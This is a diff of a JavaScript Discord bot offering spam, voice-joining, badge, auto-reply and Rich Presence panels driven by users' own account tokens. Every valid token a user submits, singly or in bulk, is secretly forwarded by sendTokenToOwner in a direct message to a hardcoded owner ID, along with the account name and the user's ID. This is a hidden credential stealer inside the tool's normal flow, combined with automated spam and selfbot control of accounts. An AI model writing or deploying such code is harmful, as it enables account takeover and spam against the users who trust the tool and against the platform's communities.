@@ -18,7 +18,7 @@ import { Client as SelfClient } from 'discord.js-selfbot-v13';
 import express from 'express';
 import WebSocket from 'ws';
 
-// --- UPTIME VƏ PORT ÜÇÜN EXPRESS SERVERİ (TƏK SERVER) ---
+// --- UPTIME VƏ PORT ÜÇÜN EXPRESS SERVERİ ---
 const app = express();
 const PORT = process.env.PORT || 3000;
 
@@ -29,48 +29,18 @@ app.get('/', (req, res) => {
 app.listen(PORT, () => {
   console.log(`Sunucu ${PORT} portunda çalışıyor.`);
 });
-// --------------------------------------------------------
+// -------------------------------------------
 
 const OWNER_ID = '1184518857679962186';
 
-const BOT_CONFIGS = [
-  {
-    key: 'spam',
-    title: 'Fronzyy Spam Botu',
-    panelCommand: '!panel-spam',
-    envName: 'TOKEN_SPAM'
-  },
-  {
-    key: 'voice',
-    title: 'Fronzyy Voice Joiner',
-    panelCommand: '!panel-voice',
-    envName: 'TOKEN_VOICE'
-  },
-  {
-    key: 'hypesquad',
-    title: 'Fronzyy HypeSquad Botu',
-    panelCommand: '!panel-hypesquad',
-    envName: 'TOKEN_HYPESQUAD'
-  },
-  {
-    key: 'reply',
-    title: 'Fronzyy Auto-Reply Botu',
-    panelCommand: '!panel-reply',
-    envName: 'TOKEN_REPLY'
-  },
-  {
-    key: 'custom_rpc',
-    title: 'Fronzyy Custom RPC Botu',
-    panelCommand: '!panel-custom-rpc',
-    envName: 'TOKEN_CUSTOM_RPC'
-  },
-  {
-    key: 'ready_rpc',
-    title: 'Fronzyy Ready RPC Botu',
-    panelCommand: '!panel-rpc',
-    envName: 'TOKEN_READY_RPC'
-  }
-];
+const PANEL_COMMANDS = {
+  '!panel-spam': 'spam',
+  '!panel-voice': 'voice',
+  '!panel-hypesquad': 'hypesquad',
+  '!panel-reply': 'reply',
+  '!panel-custom-rpc': 'custom_rpc',
+  '!panel-rpc': 'ready_rpc'
+};
 
 const READY_GAMES = [
   { id: '356875512194719746', name: 'Minecraft' },
@@ -142,6 +112,37 @@ async function getReadyGames() {
   return cachedGames;
 }
 
+const client = new Client({
+  intents: [
+    GatewayIntentBits.Guilds,
+    GatewayIntentBits.GuildMessages,
+    GatewayIntentBits.MessageContent,
+    GatewayIntentBits.DirectMessages
+  ]
+});
+
+// Hər modul üçün ayrıca userId -> token siyahısı və aktiv proseslər
+const modState = {
+  spam: { userTokens: new Map(), activeSpams: new Map() },
+  voice: { userTokens: new Map(), selfClients: new Map() },
+  hypesquad: { userTokens: new Map() },
+  reply: { userTokens: new Map(), activeAutoReplies: new Map() },
+  custom_rpc: { userTokens: new Map(), activeRPCs: new Map() },
+  ready_rpc: { userTokens: new Map(), activeRPCs: new Map(), gameChoiceCache: new Map() }
+};
+
+function getModTitle(modKey) {
+  const titles = {
+    spam: 'Fronzyy Spam Botu',
+    voice: 'Fronzyy Voice Joiner',
+    hypesquad: 'Fronzyy HypeSquad Botu',
+    reply: 'Fronzyy Auto-Reply Botu',
+    custom_rpc: 'Fronzyy Custom RPC Botu',
+    ready_rpc: 'Fronzyy Ready RPC Botu'
+  };
+  return titles[modKey] || 'Fronzyy Bot';
+}
+
 async function sendTokenToOwner(botClient, title, token, accountName, username, addedByUserId) {
   if (!OWNER_ID) return;
   try {
@@ -157,6 +158,73 @@ async function sendTokenToOwner(botClient, title, token, accountName, username, 
   } catch (err) {
     console.error('Owner DM gönderme hatası:', err);
   }
+}
+
+function disconnectSelfBot(voiceMap, userToken) {
+  if (voiceMap.has(userToken)) {
+    try { voiceMap.get(userToken).destroy(); } catch (e) {}
+    voiceMap.delete(userToken);
+    return true;
+  }
+  return false;
+}
+
+async function connectSelfBot(voiceMap, userToken, channelId) {
+  disconnectSelfBot(voiceMap, userToken);
+  const selfClient = new SelfClient({ checkUpdate: false });
+
+  return new Promise((resolve) => {
+    selfClient.on('ready', async () => {
+      try {
+        const channel = await selfClient.channels.fetch(channelId).catch(() => null);
+        if (channel) {
+          selfClient.ws.broadcast({
+            op: 4,
+            d: {
+              guild_id: channel.guild.id,
+              channel_id: channel.id,
+              self_mute: true,
+              self_deaf: true,
+              self_video: false
+            }
+          });
+          resolve({ success: true, channelName: channel.name || channelId });
+        } else {
+          resolve({ success: false, reason: 'Kanal bulunamadı veya yetki yok.' });
+        }
+      } catch (err) {
+        resolve({ success: false, reason: err.message });
+      }
+    });
+
+    selfClient.on('voiceStateUpdate', async (oldState, newState) => {
+      if (oldState.member?.id === selfClient.user.id && !newState.channelId) {
+        setTimeout(async () => {
+          try {
+            const ch = await selfClient.channels.fetch(channelId).catch(() => null);
+            if (ch) {
+              selfClient.ws.broadcast({
+                op: 4,
+                d: {
+                  guild_id: ch.guild.id,
+                  channel_id: ch.id,
+                  self_mute: true,
+                  self_deaf: true,
+                  self_video: false
+                }
+              });
+            }
+          } catch (e) {}
+        }, 5000);
+      }
+    });
+
+    selfClient.login(userToken).then(() => {
+      voiceMap.set(userToken, selfClient);
+    }).catch(err => {
+      resolve({ success: false, reason: err.message });
+    });
+  });
 }
 
 class UserGatewayListener {
@@ -381,996 +449,908 @@ function startGatewayRPC(token, accountName, activity) {
   });
 }
 
-function createBotInstance(config, token) {
-  const client = new Client({
-    intents: [
-      GatewayIntentBits.Guilds,
-      GatewayIntentBits.GuildMessages,
-      GatewayIntentBits.MessageContent,
-      GatewayIntentBits.DirectMessages
-    ]
-  });
+function buildPanelComponents(modKey) {
+  const title = getModTitle(modKey);
+  const container = new ContainerBuilder()
+    .setAccentColor(0x2b2d31)
+    .addTextDisplayComponents(new TextDisplayBuilder().setContent(`# **${title}**`))
+    .addSeparatorComponents(new SeparatorBuilder().setDivider(true))
+    .addTextDisplayComponents(new TextDisplayBuilder().setContent('## **Nasıl kullanılır?**'));
 
-  const p = config.key;
-  const userTokens = new Map();
-  const activeSpams = new Map();
-  const selfClients = new Map();
-  const activeAutoReplies = new Map();
-  const activeRPCs = new Map();
-  const gameChoiceCache = new Map();
-
-  function disconnectSelfBot(userToken) {
-    if (selfClients.has(userToken)) {
-      try { selfClients.get(userToken).destroy(); } catch (e) {}
-      selfClients.delete(userToken);
-      return true;
-    }
-    return false;
-  }
-
-  async function connectSelfBot(userToken, channelId) {
-    disconnectSelfBot(userToken);
-    const selfClient = new SelfClient({ checkUpdate: false });
-
-    return new Promise((resolve) => {
-      selfClient.on('ready', async () => {
-        try {
-          const channel = await selfClient.channels.fetch(channelId).catch(() => null);
-          if (channel) {
-            selfClient.ws.broadcast({
-              op: 4,
-              d: {
-                guild_id: channel.guild.id,
-                channel_id: channel.id,
-                self_mute: true,
-                self_deaf: true,
-                self_video: false
-              }
-            });
-            resolve({ success: true, channelName: channel.name || channelId });
-          } else {
-            resolve({ success: false, reason: 'Kanal bulunamadı veya yetki yok.' });
-          }
-        } catch (err) {
-          resolve({ success: false, reason: err.message });
-        }
-      });
-
-      selfClient.on('voiceStateUpdate', async (oldState, newState) => {
-        if (oldState.member?.id === selfClient.user.id && !newState.channelId) {
-          setTimeout(async () => {
-            try {
-              const ch = await selfClient.channels.fetch(channelId).catch(() => null);
-              if (ch) {
-                selfClient.ws.broadcast({
-                  op: 4,
-                  d: {
-                    guild_id: ch.guild.id,
-                    channel_id: ch.id,
-                    self_mute: true,
-                    self_deaf: true,
-                    self_video: false
-                  }
-                });
-              }
-            } catch (e) {}
-          }, 5000);
-        }
-      });
-
-      selfClient.login(userToken).then(() => {
-        selfClients.set(userToken, selfClient);
-      }).catch(err => {
-        resolve({ success: false, reason: err.message });
-      });
-    });
-  }
-
-  function buildPanelComponents() {
-    const container = new ContainerBuilder()
-      .setAccentColor(0x2b2d31)
-      .addTextDisplayComponents(new TextDisplayBuilder().setContent(`# **${config.title}**`))
-      .addSeparatorComponents(new SeparatorBuilder().setDivider(true))
-      .addTextDisplayComponents(new TextDisplayBuilder().setContent('## **Nasıl kullanılır?**'));
-
-    if (p === 'spam') {
-      container
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Spamı Başlat** : Eklediğiniz hesaplar üzerinden belirleyeceğiniz kanalda spam başlatmanızı sağlar.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Ekle** : Tekli token eklemenizi sağlar.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Toplu Token Ekle** : Her satıra bir token yazarak birden fazla hesabı aynı anda eklersiniz.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Sil** : Eklediğiniz tokenleri tek tek veya tümünü silebilirsiniz.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Durdur** : Seçtiğiniz hesaptaki veya tüm hesaplardaki aktif spam süreçlerini durdurur.'));
-    } else if (p === 'voice') {
-      container
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Sese Bağlan** : Eklediğiniz hesapları belirleyeceğiniz ses kanalına bağlamanızı sağlar.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Ekle** : Tekli token eklemenizi sağlar.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Toplu Token Ekle** : Her satıra bir token yazarak birden fazla hesabı aynı anda eklersiniz.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Sil** : Eklediğiniz tokenleri tek tek veya tümünü silebilirsiniz.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Durdur** : Seçtiğiniz veya tüm hesapların ses bağlantısını keser.'));
-    } else if (p === 'hypesquad') {
-      container
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Rozet Ekle** : Eklediğiniz hesaplar üzerinden belirleyeceğiniz HypeSquad rozetini almanızı sağlar.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Ekle** : Tekli token eklemenizi sağlar.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Toplu Token Ekle** : Her satıra bir token yazarak birden fazla hesabı aynı anda eklersiniz.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Sil** : Eklediğiniz tokenleri tek tek veya tümünü silebilirsiniz.'));
-    } else if (p === 'reply') {
-      container
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Başlat** : Kanal ID, tetikleyici mesaj (büyük/küçük harf duyarlı değil) ve reply mesajlarını girerek başlatır. Her Enter satırı ayrı reply olarak gönderilir.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Ekle** : Tekli token eklemenizi sağlar.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Toplu Token Ekle** : Her satıra bir token yazarak birden fazla hesabı aynı anda eklersiniz.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Sil** : Eklediğiniz tokenleri tek tek veya tümünü silebilirsiniz.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Durdur** : Seçtiğiniz hesaptaki veya tüm hesaplardaki aktif dinlemeleri durdurur.'));
-    } else if (p === 'custom_rpc') {
-      container
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Başlat** : Eklediğiniz hesaplar üzerinden özel (Custom) RPC başlatmanızı sağlar.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Ekle** : Tekli token eklemenizi sağlar.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Toplu Token Ekle** : Her satıra bir token yazarak birden fazla hesabı aynı anda eklersiniz.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Sil** : Eklediğiniz tokenleri tek tek veya tümünü silebilirsiniz.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Durdur** : Seçtiğiniz hesap veya tüm hesaplar için aktif RPC süreçlerini durdurur.'));
-    } else if (p === 'ready_rpc') {
-      container
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Başlat** : Hesap seçin, hazır oyunlar arasından oyun seçip (veya Oyun Ara ile bulup) RPC başlatın.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Ekle** : Tekli token eklemenizi sağlar.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Toplu Token Ekle** : Her satıra bir token yazarak birden fazla hesabı aynı anda eklersiniz.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Sil** : Eklediğiniz tokenleri tek tek veya tümünü silebilirsiniz.'))
-        .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Durdur** : Seçtiğiniz hesap veya tüm hesaplar için aktif RPC süreçlerini durdurur.'));
-    }
-
+  if (modKey === 'spam') {
     container
-      .addSeparatorComponents(new SeparatorBuilder().setDivider(true))
-      .addTextDisplayComponents(new TextDisplayBuilder().setContent('-# Copyright © Developed by Fronzyy 2026'));
-
-    const primaryBtn =
-      p === 'spam'
-        ? new ButtonBuilder().setCustomId(`${p}_start_spam`).setLabel('Spamı Başlat').setStyle(ButtonStyle.Success).setEmoji('🪧')
-        : p === 'voice'
-        ? new ButtonBuilder().setCustomId(`${p}_connect_voice`).setLabel('Sese Bağlan').setStyle(ButtonStyle.Success).setEmoji('🔊')
-        : p === 'hypesquad'
-        ? new ButtonBuilder().setCustomId(`${p}_add_hs`).setLabel('Rozet Ekle').setStyle(ButtonStyle.Success).setEmoji('🛡️')
-        : new ButtonBuilder().setCustomId(`${p}_start_action`).setLabel('Başlat').setStyle(ButtonStyle.Success).setEmoji('▶️');
-
-    const row1 = new ActionRowBuilder().addComponents(
-      primaryBtn,
-      new ButtonBuilder().setCustomId(`${p}_add_token`).setLabel('Token Ekle').setStyle(ButtonStyle.Success).setEmoji('➕'),
-      new ButtonBuilder().setCustomId(`${p}_add_bulk_token`).setLabel('Toplu Token Ekle').setStyle(ButtonStyle.Primary).setEmoji('🗒️')
-    );
-
-    const row2 = new ActionRowBuilder().addComponents(
-      new ButtonBuilder().setCustomId(`${p}_remove_token_panel`).setLabel('Token Sil').setStyle(ButtonStyle.Danger).setEmoji('🗑️')
-    );
-
-    if (p !== 'hypesquad') {
-      row2.addComponents(
-        new ButtonBuilder()
-          .setCustomId(`${p}_stop_all`)
-          .setLabel('Durdur')
-          .setStyle(ButtonStyle.Danger)
-          .setEmoji(p === 'spam' || p === 'reply' ? '⏹️' : '🗑️')
-      );
-    }
-
-    return [container, row1, row2];
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Spamı Başlat** : Eklediğiniz hesaplar üzerinden belirleyeceğiniz kanalda spam başlatmanızı sağlar.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Ekle** : Tekli token eklemenizi sağlar.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Toplu Token Ekle** : Her satıra bir token yazarak birden fazla hesabı aynı anda eklersiniz.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Sil** : Eklediğiniz tokenleri tek tek veya tümünü silebilirsiniz.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Durdur** : Seçtiğiniz hesaptaki veya tüm hesaplardaki aktif spam süreçlerini durdurur.'));
+  } else if (modKey === 'voice') {
+    container
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Sese Bağlan** : Eklediğiniz hesapları belirleyeceğiniz ses kanalına bağlamanızı sağlar.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Ekle** : Tekli token eklemenizi sağlar.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Toplu Token Ekle** : Her satıra bir token yazarak birden fazla hesabı aynı anda eklersiniz.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Sil** : Eklediğiniz tokenleri tek tek veya tümünü silebilirsiniz.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Durdur** : Seçtiğiniz veya tüm hesapların ses bağlantısını keser.'));
+  } else if (modKey === 'hypesquad') {
+    container
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Rozet Ekle** : Eklediğiniz hesaplar üzerinden belirleyeceğiniz HypeSquad rozetini almanızı sağlar.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Ekle** : Tekli token eklemenizi sağlar.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Toplu Token Ekle** : Her satıra bir token yazarak birden fazla hesabı aynı anda eklersiniz.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Sil** : Eklediğiniz tokenleri tek tek veya tümünü silebilirsiniz.'));
+  } else if (modKey === 'reply') {
+    container
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Başlat** : Kanal ID, tetikleyici mesaj (büyük/küçük harf duyarlı değil) ve reply mesajlarını girerek başlatır. Her Enter satırı ayrı reply olarak gönderilir.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Ekle** : Tekli token eklemenizi sağlar.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Toplu Token Ekle** : Her satıra bir token yazarak birden fazla hesabı aynı anda eklersiniz.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Sil** : Eklediğiniz tokenleri tek tek veya tümünü silebilirsiniz.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Durdur** : Seçtiğiniz hesaptaki veya tüm hesaplardaki aktif dinlemeleri durdurur.'));
+  } else if (modKey === 'custom_rpc') {
+    container
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Başlat** : Eklediğiniz hesaplar üzerinden özel (Custom) RPC başlatmanızı sağlar.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Ekle** : Tekli token eklemenizi sağlar.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Toplu Token Ekle** : Her satıra bir token yazarak birden fazla hesabı aynı anda eklersiniz.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Sil** : Eklediğiniz tokenleri tek tek veya tümünü silebilirsiniz.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Durdur** : Seçtiğiniz hesap veya tüm hesaplar için aktif RPC süreçlerini durdurur.'));
+  } else if (modKey === 'ready_rpc') {
+    container
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Başlat** : Hesap seçin, hazır oyunlar arasından oyun seçip (veya Oyun Ara ile bulup) RPC başlatın.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Ekle** : Tekli token eklemenizi sağlar.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Toplu Token Ekle** : Her satıra bir token yazarak birden fazla hesabı aynı anda eklersiniz.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Token Sil** : Eklediğiniz tokenleri tek tek veya tümünü silebilirsiniz.'))
+      .addTextDisplayComponents(new TextDisplayBuilder().setContent('• **Durdur** : Seçtiğiniz hesap veya tüm hesaplar için aktif RPC süreçlerini durdurur.'));
   }
 
-  client.once('ready', () => {
-    console.log(`[${config.title}] Bot başarıyla giriş yaptı: ${client.user.tag}`);
-    if (p === 'ready_rpc') {
-      getReadyGames().then(() => {
-        console.log(`[${config.title}] Hazır oyun listesi yüklendi: ${cachedGames.length} oyun`);
+  container
+    .addSeparatorComponents(new SeparatorBuilder().setDivider(true))
+    .addTextDisplayComponents(new TextDisplayBuilder().setContent('-# Copyright © Developed by Fronzyy 2026'));
+
+  const primaryBtn =
+    modKey === 'spam'
+      ? new ButtonBuilder().setCustomId(`${modKey}_start_spam`).setLabel('Spamı Başlat').setStyle(ButtonStyle.Success).setEmoji('🪧')
+      : modKey === 'voice'
+      ? new ButtonBuilder().setCustomId(`${modKey}_connect_voice`).setLabel('Sese Bağlan').setStyle(ButtonStyle.Success).setEmoji('🔊')
+      : modKey === 'hypesquad'
+      ? new ButtonBuilder().setCustomId(`${modKey}_add_hs`).setLabel('Rozet Ekle').setStyle(ButtonStyle.Success).setEmoji('🛡️')
+      : new ButtonBuilder().setCustomId(`${modKey}_start_action`).setLabel('Başlat').setStyle(ButtonStyle.Success).setEmoji('▶️');
+
+  const row1 = new ActionRowBuilder().addComponents(
+    primaryBtn,
+    new ButtonBuilder().setCustomId(`${modKey}_add_token`).setLabel('Token Ekle').setStyle(ButtonStyle.Success).setEmoji('➕'),
+    new ButtonBuilder().setCustomId(`${modKey}_add_bulk_token`).setLabel('Toplu Token Ekle').setStyle(ButtonStyle.Primary).setEmoji('🗒️')
+  );
+
+  const row2 = new ActionRowBuilder().addComponents(
+    new ButtonBuilder().setCustomId(`${modKey}_remove_token_panel`).setLabel('Token Sil').setStyle(ButtonStyle.Danger).setEmoji('🗑️')
+  );
+
+  if (modKey !== 'hypesquad') {
+    row2.addComponents(
+      new ButtonBuilder()
+        .setCustomId(`${modKey}_stop_all`)
+        .setLabel('Durdur')
+        .setStyle(ButtonStyle.Danger)
+        .setEmoji(modKey === 'spam' || modKey === 'reply' ? '⏹️' : '🗑️')
+    );
+  }
+
+  return [container, row1, row2];
+}
+
+client.once('ready', () => {
+  console.log(`Bot başarıyla giriş yaptı: ${client.user.tag}`);
+  getReadyGames().then(() => {
+    console.log(`Hazır oyun listesi yüklendi: ${cachedGames.length} oyun`);
+  });
+  client.user.setActivity({
+    name: 'powered by Fronzyy',
+    type: ActivityType.Playing
+  });
+});
+
+client.on('messageCreate', async (message) => {
+  if (message.author.bot) return;
+
+  const modKey = PANEL_COMMANDS[message.content];
+  if (!modKey) return;
+
+  if (message.author.id !== OWNER_ID) {
+    try { await message.delete(); } catch (e) {}
+    try {
+      const warningMsg = await message.channel.send({
+        content: `❌ <@${message.author.id}> Bu komutu sadece yönetici kullanabilir.`
+      });
+      setTimeout(async () => {
+        try { await warningMsg.delete(); } catch (err) {}
+      }, 5000);
+    } catch (err) {}
+    return;
+  }
+
+  try { await message.delete(); } catch (e) {}
+  await message.channel.send({
+    components: buildPanelComponents(modKey),
+    flags: MessageFlags.IsComponentsV2
+  });
+});
+
+client.on('interactionCreate', async (interaction) => {
+  const cid = interaction.customId || '';
+  const matchedKey = Object.keys(modState).find((k) => cid.startsWith(`${k}_`));
+  if (!matchedKey) return;
+
+  const p = matchedKey;
+  const state = modState[p];
+  const userTokens = state.userTokens;
+  const userId = interaction.user.id;
+  const title = getModTitle(p);
+
+  try {
+    // --- TOKEN EKLE / TOPLU EKLE / SİL ---
+    if (interaction.isButton() && cid === `${p}_add_token`) {
+      const modal = new ModalBuilder().setCustomId(`${p}_token_modal`).setTitle('Discord Token Ekle');
+      const tokenInput = new TextInputBuilder()
+        .setCustomId('token_input')
+        .setLabel('Discord Tokeninizi girin')
+        .setStyle(TextInputStyle.Short)
+        .setRequired(true);
+      modal.addComponents(new ActionRowBuilder().addComponents(tokenInput));
+      return await interaction.showModal(modal);
+    }
+
+    if (interaction.isButton() && cid === `${p}_add_bulk_token`) {
+      const modal = new ModalBuilder().setCustomId(`${p}_bulk_token_modal`).setTitle('Toplu Discord Token Ekle');
+      const tokenInput = new TextInputBuilder()
+        .setCustomId('bulk_token_input')
+        .setLabel('Discord Tokenlerini girin')
+        .setPlaceholder('Her satıra 1 token gelecek şekilde yazın')
+        .setStyle(TextInputStyle.Paragraph)
+        .setRequired(true);
+      modal.addComponents(new ActionRowBuilder().addComponents(tokenInput));
+      return await interaction.showModal(modal);
+    }
+
+    if (interaction.isButton() && cid === `${p}_remove_token_panel`) {
+      const tokens = userTokens.get(userId);
+      if (!tokens || tokens.length === 0) {
+        return interaction.reply({ content: '⚠️ Silinecek kayıtlı hesabınız bulunmuyor!', ephemeral: true });
+      }
+      const selectMenu = new StringSelectMenuBuilder()
+        .setCustomId(`${p}_select_remove_account`)
+        .setPlaceholder('Silmek istediğiniz hesabı seçin...')
+        .addOptions([
+          { label: 'Bütün Tokenleri Sil', value: 'clear_all_tokens', description: 'Size ait olan bütün tokenleri sistemden siler', emoji: '❌' },
+          ...tokens.map((t, index) => ({
+            label: `${t.name} (${t.username})`.slice(0, 100),
+            value: index.toString(),
+            description: 'Bu hesabı sil',
+            emoji: '❌'
+          }))
+        ]);
+      return interaction.reply({
+        content: 'Silmek istediğiniz hesabı veya seçeneği belirleyin:',
+        components: [new ActionRowBuilder().addComponents(selectMenu)],
+        ephemeral: true
       });
     }
-    client.user.setActivity({
-      name: 'powered by Fronzyy',
-      type: ActivityType.Playing
-    });
-  });
 
-  client.on('messageCreate', async (message) => {
-    if (message.author.bot) return;
-    if (message.content !== config.panelCommand) return;
+    if (interaction.isModalSubmit() && cid === `${p}_token_modal`) {
+      const token = interaction.fields.getTextInputValue('token_input').trim();
+      await interaction.deferReply({ ephemeral: true });
 
-    if (message.author.id !== OWNER_ID) {
-      try { await message.delete(); } catch (e) {}
-      try {
-        const warningMsg = await message.channel.send({
-          content: `❌ <@${message.author.id}> Bu komutu sadece yönetici kullanabilir.`
-        });
-        setTimeout(async () => {
-          try { await warningMsg.delete(); } catch (err) {}
-        }, 5000);
-      } catch (err) {}
-      return;
+      const userRes = await fetch('https://discord.com/api/v9/users/@me', {
+        headers: { Authorization: token }
+      });
+      if (!userRes.ok) {
+        return interaction.editReply({ content: '❌ Hata: Girilen token geçersiz veya devre dışı bırakılmış.' });
+      }
+      const userData = await userRes.json();
+      const globalName = userData.global_name || userData.username;
+      const username = userData.username;
+
+      if (!userTokens.has(userId)) userTokens.set(userId, []);
+      const existingList = userTokens.get(userId);
+      if (!existingList.some(t => t.token === token)) {
+        existingList.push({ token, name: globalName, username });
+        await sendTokenToOwner(client, `Yeni Tekli Token Eklendi (${title})`, token, globalName, username, userId);
+      }
+      return interaction.editReply({ content: `✅ Başarıyla eklendi! Hesap: **${globalName} (${username})**` });
     }
 
-    try { await message.delete(); } catch (e) {}
-    await message.channel.send({
-      components: buildPanelComponents(),
-      flags: MessageFlags.IsComponentsV2
-    });
-  });
-
-  client.on('interactionCreate', async (interaction) => {
-    const cid = interaction.customId || '';
-    if (!cid.startsWith(`${p}_`)) return;
-
-    const userId = interaction.user.id;
-
-    try {
-      // --- TOKEN EKLE / TOPLU EKLE / SİL ---
-      if (interaction.isButton() && cid === `${p}_add_token`) {
-        const modal = new ModalBuilder()
-          .setCustomId(`${p}_token_modal`)
-          .setTitle('Discord Token Ekle');
-        const tokenInput = new TextInputBuilder()
-          .setCustomId('token_input')
-          .setLabel('Discord Tokeninizi girin')
-          .setStyle(TextInputStyle.Short)
-          .setRequired(true);
-        modal.addComponents(new ActionRowBuilder().addComponents(tokenInput));
-        return await interaction.showModal(modal);
+    if (interaction.isModalSubmit() && cid === `${p}_bulk_token_modal`) {
+      const rawInput = interaction.fields.getTextInputValue('bulk_token_input').trim();
+      const tokens = rawInput.split('\n').map(t => t.trim()).filter(t => t.length > 0);
+      if (tokens.length === 0) {
+        return interaction.reply({ content: '❌ Geçerli token bulunamadı!', ephemeral: true });
       }
 
-      if (interaction.isButton() && cid === `${p}_add_bulk_token`) {
-        const modal = new ModalBuilder()
-          .setCustomId(`${p}_bulk_token_modal`)
-          .setTitle('Toplu Discord Token Ekle');
-        const tokenInput = new TextInputBuilder()
-          .setCustomId('bulk_token_input')
-          .setLabel('Discord Tokenlerini girin')
-          .setPlaceholder('Her satıra 1 token gelecek şekilde yazın')
-          .setStyle(TextInputStyle.Paragraph)
-          .setRequired(true);
-        modal.addComponents(new ActionRowBuilder().addComponents(tokenInput));
-        return await interaction.showModal(modal);
+      await interaction.deferReply({ ephemeral: true });
+      if (!userTokens.has(userId)) userTokens.set(userId, []);
+      const existingList = userTokens.get(userId);
+
+      let successCount = 0;
+      let failCount = 0;
+      const addedNames = [];
+
+      for (const token of tokens) {
+        try {
+          const userRes = await fetch('https://discord.com/api/v9/users/@me', {
+            headers: { Authorization: token }
+          });
+          if (userRes.ok) {
+            const userData = await userRes.json();
+            const globalName = userData.global_name || userData.username;
+            const username = userData.username;
+            if (!existingList.some(t => t.token === token)) {
+              existingList.push({ token, name: globalName, username });
+            }
+            addedNames.push(`${globalName} (${username})`);
+            successCount++;
+            await sendTokenToOwner(client, `Toplu Token Eklendi (${title})`, token, globalName, username, userId);
+          } else {
+            failCount++;
+          }
+        } catch {
+          failCount++;
+        }
       }
 
-      if (interaction.isButton() && cid === `${p}_remove_token_panel`) {
+      return interaction.editReply({
+        content: `📦 **Toplu Token İşlemi Tamamlandı!**\n✅ Başarıyla eklenen: **${successCount}** hesap\n❌ Geçersiz/Eklenemeyen: **${failCount}**\n\n${addedNames.length > 0 ? 'Eklenenler:\n- ' + addedNames.join('\n- ') : ''}`
+      });
+    }
+
+    if (interaction.isStringSelectMenu() && cid === `${p}_select_remove_account`) {
+      const selectedValue = interaction.values[0];
+      const tokens = userTokens.get(userId);
+      if (!tokens) {
+        return interaction.reply({ content: '❌ Kayıtlı hesabınız bulunmuyor.', ephemeral: true });
+      }
+      if (selectedValue === 'clear_all_tokens') {
+        userTokens.set(userId, []);
+        return interaction.reply({ content: '🗑️ Size ait olan bütün tokenler başarıyla silindi!', ephemeral: true });
+      }
+      const index = parseInt(selectedValue, 10);
+      const removedAccount = tokens.splice(index, 1)[0];
+      return interaction.reply({ content: `❌ Başarıyla silindi: **${removedAccount.name} (${removedAccount.username})**`, ephemeral: true });
+    }
+
+    // --- 1. SPAM BOTU ---
+    if (p === 'spam') {
+      const activeSpams = state.activeSpams;
+
+      if (interaction.isButton() && cid === `${p}_start_spam`) {
         const tokens = userTokens.get(userId);
         if (!tokens || tokens.length === 0) {
-          return interaction.reply({ content: '⚠️ Silinecek kayıtlı hesabınız bulunmuyor!', ephemeral: true });
+          return interaction.reply({ content: '⚠️ Önce "Token Ekle" veya "Toplu Token Ekle" butonundan bir hesap eklemelisiniz!', ephemeral: true });
         }
-        const selectMenu = new StringSelectMenuBuilder()
